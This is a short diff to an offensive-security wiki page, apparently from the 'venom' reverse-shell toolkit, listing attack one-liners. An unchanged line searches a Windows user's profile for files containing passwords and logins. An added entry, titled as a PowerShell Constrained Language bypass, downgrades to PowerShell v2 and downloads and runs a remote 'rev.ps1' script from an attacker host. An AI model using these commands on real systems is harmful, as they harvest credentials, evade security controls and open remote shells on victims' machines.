@@ -268,6 +268,10 @@
 
     cd $Env:USERPROFILE|findstr /s /I "passw" *.txt *.log >> $Env:TMP\passwd.txt;cd $Env:USERPROFILE|findstr /s /I "login" *.txt *.log >> $Env:TMP\passwd.txt;Get-Content $Env:TMP\passwd.txt;Remove-Item $Env:TMP\passwd.txt -Force
 
+⭕ Powershell Constrained Language Bypass 🔑 **Privileges:** UserLand
+
+    powershell -v 2 -command "IEX (New-Object Net.WebClient).DownloadString('http://ATTACKER_IP/rev.ps1')"
+
 **[^] - [Jump to Top](https://github.com/r00t-3xp10it/venom/wiki/CmdLine-&-Scripts-for-reverse-TCP-shell-addicts#octocat-description)**<br />
 <br /><br />
 
